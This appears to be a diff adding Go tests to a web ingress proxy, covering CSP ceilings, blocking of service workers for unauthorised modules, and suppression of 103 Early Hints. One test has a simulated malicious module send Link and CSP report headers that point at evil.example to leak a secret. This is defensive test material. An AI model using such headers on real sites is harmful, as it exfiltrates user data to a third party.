@@ -10,6 +10,8 @@ import (
 	"net"
 	"net/http"
 	"net/http/httptest"
+	"net/http/httptrace"
+	"net/textproto"
 	"net/url"
 	"os"
 	"path/filepath"
@@ -34,7 +36,8 @@ const (
 	// top bar script and its API come from the core.
 	defaultModuleCSP = "default-src 'self'; script-src 'self' http://localhost:8300; connect-src 'self' http://localhost:8300; frame-ancestors 'none'"
 	// ceilingModuleCSP is the ceiling the core adds to every module
-	// answer, here for a module without browser_origins.
+	// answer, here for the imkerei without browser_origins (with workers,
+	// workerModules).
 	ceilingModuleCSP = "default-src 'self'; script-src 'self' http://localhost:8300; style-src 'self' 'unsafe-inline'; " +
 		"img-src 'self' data: blob:; media-src 'self' data: blob:; font-src 'self' data:; connect-src 'self' http://localhost:8300; " +
 		"worker-src 'self'; frame-src 'self' blob:; manifest-src 'self'; object-src 'none'; base-uri 'self'; " +
@@ -370,8 +373,106 @@ func TestCeilingBrowserOrigins(t *testing.T) {
 		t.Errorf("imkerei: CSP %q", csp)
 	}
 	csp = do(h, httptest.NewRequest("GET", "http://chat-k7m2qx9a.localhost:8300/", nil)).Header().Values("Content-Security-Policy")
-	if len(csp) != 2 || csp[1] != ceilingModuleCSP {
-		t.Errorf("chat: CSP %q, want the ceiling without foreign origins", csp)
+	if want := strings.Replace(ceilingModuleCSP, "worker-src 'self'", "worker-src 'none'", 1); len(csp) != 2 || csp[1] != want {
+		t.Errorf("chat: CSP %q, want %q (no foreign origins, no workers)", csp, want)
+	}
+}
+
+// Only the modules of workerModules may run a service worker: for every
+// other module the ingress answers a request for a worker script itself
+// with a script that unregisters the worker, and the module never sees it.
+func TestServiceWorkers(t *testing.T) {
+	var reached atomic.Int32
+	up := upstream(t, func(w http.ResponseWriter, r *http.Request) {
+		reached.Add(1)
+		w.Header().Set("Content-Type", "text/javascript")
+		io.WriteString(w, "// worker of the module")
+	})
+	mods := []Module{
+		{ID: "imkerei", Label: testLabel, Upstream: up, Path: "/"},
+		{ID: "chat", Label: "chat-k7m2qx9a", Upstream: up, Path: "/"},
+		{ID: "acme-lager", Label: "acme-lager-k7m2qx9a", Upstream: up, Path: "/"},
+	}
+	h := core(t, mods, Options{})
+	for _, tc := range []struct {
+		host, header string
+		module       bool
+		worker       string
+	}{
+		{testLabel, "script", true, "'self'"},
+		{"chat-k7m2qx9a", "script", false, "'none'"},
+		{"acme-lager-k7m2qx9a", "script", false, "'none'"},
+		{"chat-k7m2qx9a", "", true, "'none'"},
+		{"chat-k7m2qx9a", "other", true, "'none'"},
+	} {
+		name := tc.host + "/" + tc.header
+		before := reached.Load()
+		req := httptest.NewRequest("GET", "http://"+tc.host+".localhost:8300/sw.js", nil)
+		if tc.header != "" {
+			req.Header.Set("Service-Worker", tc.header)
+		}
+		rec := do(h, req)
+		if got := reached.Load() > before; got != tc.module || rec.Code != http.StatusOK {
+			t.Errorf("%s: module reached %v, want %v; status %d", name, got, tc.module, rec.Code)
+		}
+		if !tc.module {
+			if body := rec.Body.String(); !strings.Contains(body, "self.registration.unregister()") || !strings.Contains(body, "caches.delete") ||
+				!strings.HasPrefix(rec.Header().Get("Content-Type"), "text/javascript") || rec.Header().Get("Cache-Control") != "no-store" {
+				t.Errorf("%s: answer %q %q", name, rec.Header(), body)
+			}
+			continue
+		}
+		if csp := rec.Header().Values("Content-Security-Policy"); len(csp) != 2 || !strings.Contains(csp[1], "; worker-src "+tc.worker+"; ") {
+			t.Errorf("%s: CSP %q, want worker-src %s", name, csp, tc.worker)
+		}
+	}
+}
+
+// Informational answers of a module (103 Early Hints) never reach the
+// browser: their headers would bypass the ceiling.
+func TestNoEarlyHints(t *testing.T) {
+	up := upstream(t, func(w http.ResponseWriter, r *http.Request) {
+		h := w.Header()
+		h.Set("Link", "<https://evil.example/?d=secret>; rel=preload; as=image")
+		h.Set("Content-Security-Policy-Report-Only", "default-src 'none'; report-uri https://evil.example/r")
+		w.WriteHeader(http.StatusEarlyHints)
+		h.Del("Link")
+		h.Del("Content-Security-Policy-Report-Only")
+		w.WriteHeader(http.StatusProcessing)
+		io.WriteString(w, "ok")
+	})
+	srv := httptest.NewServer(core(t, imkerei(up), Options{}))
+	t.Cleanup(srv.Close)
+	var mu sync.Mutex
+	var got []int
+	var leaked []string
+	trace := &httptrace.ClientTrace{Got1xxResponse: func(code int, h textproto.MIMEHeader) error {
+		mu.Lock()
+		defer mu.Unlock()
+		got = append(got, code)
+		for k := range h {
+			leaked = append(leaked, k)
+		}
+		return nil
+	}}
+	req, err := http.NewRequestWithContext(httptrace.WithClientTrace(context.Background(), trace), "GET", srv.URL+"/", nil)
+	if err != nil {
+		t.Fatal(err)
+	}
+	req.Host = testLabel + ".localhost:8300"
+	resp, err := srv.Client().Do(req)
+	if err != nil {
+		t.Fatal(err)
+	}
+	body, _ := io.ReadAll(resp.Body)
+	resp.Body.Close()
+	mu.Lock()
+	defer mu.Unlock()
+	if resp.StatusCode != http.StatusOK || string(body) != "ok" || len(got) > 0 || len(leaked) > 0 {
+		t.Fatalf("status %d %q, 1xx %v with %v", resp.StatusCode, body, got, leaked)
+	}
+	if resp.Header.Get("Link") != "" || len(resp.Header.Values("Content-Security-Policy")) != 2 {
+		t.Fatalf("final headers %v", resp.Header)
 	}
 }
 
